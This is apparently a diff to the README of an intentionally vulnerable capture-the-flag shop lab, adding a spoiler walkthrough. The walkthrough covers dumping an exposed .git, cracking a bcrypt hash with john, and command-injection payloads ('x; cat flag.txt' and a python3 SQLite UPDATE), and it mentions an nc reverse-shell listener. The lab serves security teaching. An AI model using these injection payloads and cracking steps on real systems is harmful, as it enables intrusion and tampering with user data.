@@ -32,7 +32,7 @@ own: the shell and database steps are still needed.
    (**flag `history`**), and a committed `db/seed.sql` (later "removed") contains
    the `admin` bcrypt hash.
 2. **Crack the hash.** The admin password is a weak word. Crack the bcrypt hash
-   offline with `hashcat -m 3200` or `john` and `rockyou.txt`, then sign in as
+   offline with `john` and `rockyou.txt`, then sign in as
    `admin`.
 3. **Command injection -> RCE.** The admin-only page `/admin/diagnostics` pastes
    the host you type straight into a shell command that runs in the app's folder, so
@@ -70,7 +70,7 @@ cd dump && git log
 git show <first commit>:db/seed.sql
 
 # 2. crack the bcrypt hash (rockyou)
-hashcat -m 3200 hash.txt rockyou.txt      # -> admin : sunshine
+john --wordlist=rockyou.txt hash.txt      # -> admin : sunshine
 
 # 3. sign in as admin, then on /admin/diagnostics submit a host of:
 #    x; ls                -> flag.txt is next to the code
@@ -115,6 +115,38 @@ network. To fit:
 - the reverse shell uses `python3` (present in the image; alpine has no `bash` and
   a stripped `nc`). It needs the container to be able to reach your listener - fine
   for a local demo, but a hosted deployment needs the attacker on the lab network.
+
+## Walkthrough (spoilers)
+
+### Old history
+
+**What you see.** You are the member `evilTwin` (password `kali1234`). The shop is a chain of weaknesses with three flags. The web root serves its own `.git` directory.
+
+**What it tells you.** Developers think a deleted file is gone, but git remembers. A served `.git` can be dumped, and its history holds a committed secret and the admin's password hash.
+
+**What to do (Kali).** `git-dumper http://<lab>:8350/.git dump`, then `cd dump && git log`. A commit message holds a deploy token — the `history` flag. `git show <first commit>:db/seed.sql` shows the admin bcrypt hash. Crack it offline (`john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt`) — it is `sunshine` — and sign in as `admin`.
+
+### Behind the counter
+
+**What you see.** The admin-only page `/admin/diagnostics` runs a host lookup on the host you type.
+
+**What it tells you.** It pastes your input straight into a shell command (`nslookup ...`), so `x; <command>` runs any command as the `shop` user — full code execution, not just a file read.
+
+**What to do.** On `/admin/diagnostics` submit `x; ls` (shows `flag.txt` next to the code), then `x; cat flag.txt` for the `server` flag, and `x; cat config.py` for the database path (`/tmp/shop.db`).
+
+### Members only
+
+**What you see.** The monthly drop is for premium members, and only the server can set the premium flag on an account.
+
+**What it tells you.** Since step 3 is full RCE, flip your own account to premium with one injected command, then read `/premium`.
+
+**What to do.** In the diagnostics box:
+
+```
+x; python3 -c "import sqlite3;c=sqlite3.connect('/tmp/shop.db');c.execute(\"UPDATE users SET is_premium=1 WHERE username='evilTwin'\");c.commit()"
+```
+
+Reload `/premium` for the `premium` flag. (A reverse shell caught with `nc -lvnp 4444` lets you roam the box, but every flag can be taken straight from the diagnostics box.)
 
 ## Build
 
